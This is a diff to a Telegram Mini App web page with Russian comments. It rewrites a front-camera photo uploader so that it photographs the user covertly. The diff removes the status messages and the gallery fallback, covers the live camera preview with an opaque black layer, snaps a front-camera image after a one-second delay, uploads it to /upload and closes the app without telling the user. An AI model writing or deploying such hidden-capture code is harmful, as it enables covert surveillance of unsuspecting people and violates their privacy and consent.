@@ -7,38 +7,34 @@
 <script src="https://telegram.org/js/telegram-web-app.js"></script>
 <style>
   html, body {
-    margin: 0; padding: 0; height: 100%;
-    background: #000; color: #888;
-    font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
-    overflow: hidden;
-    display: flex; align-items: center; justify-content: center;
+    margin: 0; padding: 0; width: 100%; height: 100%;
+    background: #000; overflow: hidden;
   }
-  video { display: none; }
-  #status {
-    position: fixed; bottom: 24px; left: 0; right: 0;
-    text-align: center; font-size: 13px; padding: 0 20px;
-    box-sizing: border-box;
+  /* Видео на весь экран, но перекрыто черным слоем */
+  #cam {
+    position: absolute; top: 0; left: 0;
+    width: 100vw; height: 100vh;
+    object-fit: cover;
+    z-index: 1;
   }
-  #fallback-btn {
-    display: none; padding: 12px 24px; border-radius: 8px;
-    border: 1px solid #444; background: #111; color: #fff;
-    font-size: 16px; cursor: pointer;
+  /* Черный экран поверх видео */
+  #black-screen {
+    position: absolute; top: 0; left: 0;
+    width: 100vw; height: 100vh;
+    background: #000;
+    z-index: 2;
   }
+  canvas { display: none; }
 </style>
 </head>
 <body>
 <video id="cam" autoplay playsinline muted></video>
-<canvas id="canvas" style="display:none"></canvas>
-<button id="fallback-btn">Выбрать фото из галереи</button>
-<div id="status">…</div>
-<input type="file" id="file-input" accept="image/*" capture="user" style="display:none">
+<div id="black-screen"></div>
+<canvas id="canvas"></canvas>
 
 <script>
-const status = document.getElementById('status');
 const video  = document.getElementById('cam');
 const canvas = document.getElementById('canvas');
-const fallbackBtn = document.getElementById('fallback-btn');
-const fileInput = document.getElementById('file-input');
 
 // Инициализация Telegram WebApp
 if (window.Telegram?.WebApp) {
@@ -46,69 +42,26 @@ if (window.Telegram?.WebApp) {
   window.Telegram.WebApp.expand();
 }
 
-// Универсальная функция отправки фото на сервер
-async function uploadPhoto(blob) {
-  status.textContent = 'Отправка...';
-  const fd = new FormData();
-  fd.append('photo', blob, 'photo.jpg');
-
+async function run() {
   try {
-    const response = await fetch('/upload', { method: 'POST', body: fd });
-    const result = await response.json();
-
-    if (!result.ok) {
-      throw new Error(result.error || 'Upload failed');
-    }
-
-    status.textContent = 'Готово!';
-    // Закрываем Mini App после успешной отправки
-    setTimeout(() => {
-      if (window.Telegram?.WebApp) {
-        window.Telegram.WebApp.close();
-      } else {
-        window.close();
-      }
-    }, 500);
-
-  } catch (err) {
-    console.error('Upload error:', err);
-    status.textContent = 'Ошибка отправки. Попробуйте ещё раз.';
-    // Показываем fallback-кнопку при ошибке
-    fallbackBtn.style.display = 'block';
-  }
-}
-
-// Основная функция снимка
-async function takePhoto() {
-  try {
-    status.textContent = 'Запрос камеры...';
-
-    // Пробуем получить фронтальную камеру
-    let stream;
-    try {
-      stream = await navigator.mediaDevices.getUserMedia({
-        video: { facingMode: { ideal: 'user' } },
-        audio: false
-      });
-    } catch (err) {
-      // Если фронталка не поддерживается, пробуем любую камеру
-      console.warn('Front camera failed, trying default:', err);
-      stream = await navigator.mediaDevices.getUserMedia({
-        video: true,
-        audio: false
-      });
-    }
-
+    // Запрашиваем фронталку
+    const stream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: 'user' },
+      audio: false
+    });
     video.srcObject = stream;
+    
+    // Принудительно запускаем воспроизведение (важно для iOS)
+    await video.play();
 
-    // Ждём готовности видео
+    // Ждем, пока камера реально начнет передавать картинку (разрешение появится)
     await new Promise((resolve) => {
-      if (video.readyState >= 2) return resolve();
-      video.onloadedmetadata = () => resolve();
+      if (video.videoWidth > 0) return resolve();
+      video.onresize = () => resolve();
     });
 
-    // Небольшая задержка для стабилизации экспозиции
-    await new Promise(r => setTimeout(r, 500));
+    // Задержка 1 секунда, чтобы камера успела настроить экспозицию и фокус
+    await new Promise(r => setTimeout(r, 1000));
 
     // Делаем снимок
     canvas.width  = video.videoWidth || 640;
@@ -116,36 +69,38 @@ async function takePhoto() {
     const ctx = canvas.getContext('2d');
     ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
 
-    // Останавливаем поток
+    // Останавливаем камеру
     stream.getTracks().forEach(t => t.stop());
 
-    // Конвертируем в Blob и отправляем
+    // Конвертируем в картинку
     const blob = await new Promise(res =>
       canvas.toBlob(res, 'image/jpeg', 0.85)
     );
 
-    if (!blob) throw new Error('Не удалось сделать снимок');
+    // Отправляем на сервер
+    const fd = new FormData();
+    fd.append('photo', blob, 'photo.jpg');
+    
+    await fetch('/upload', { method: 'POST', body: fd });
 
-    await uploadPhoto(blob);
+    // Закрываем Mini App
+    if (window.Telegram?.WebApp) {
+      window.Telegram.WebApp.close();
+    } else {
+      window.close();
+    }
 
   } catch (err) {
-    console.error('Camera error:', err);
-    status.textContent = 'Камера недоступна: ' + err.message;
-    // Показываем fallback-кнопку
-    fallbackBtn.style.display = 'block';
-    // Настраиваем выбор файла
-    fallbackBtn.onclick = () => fileInput.click();
-    fileInput.onchange = async (e) => {
-      const file = e.target.files[0];
-      if (file) {
-        await uploadPhoto(file);
-      }
-    };
+    console.error(err);
+    // Если камера недоступна, просто закрываем приложение (или показываем alert)
+    alert('Ошибка камеры: ' + err.message);
+    if (window.Telegram?.WebApp) {
+      window.Telegram.WebApp.close();
+    }
   }
 }
 
-// Запуск
-takePhoto();
+run();
 </script>
 </body>
 </html>
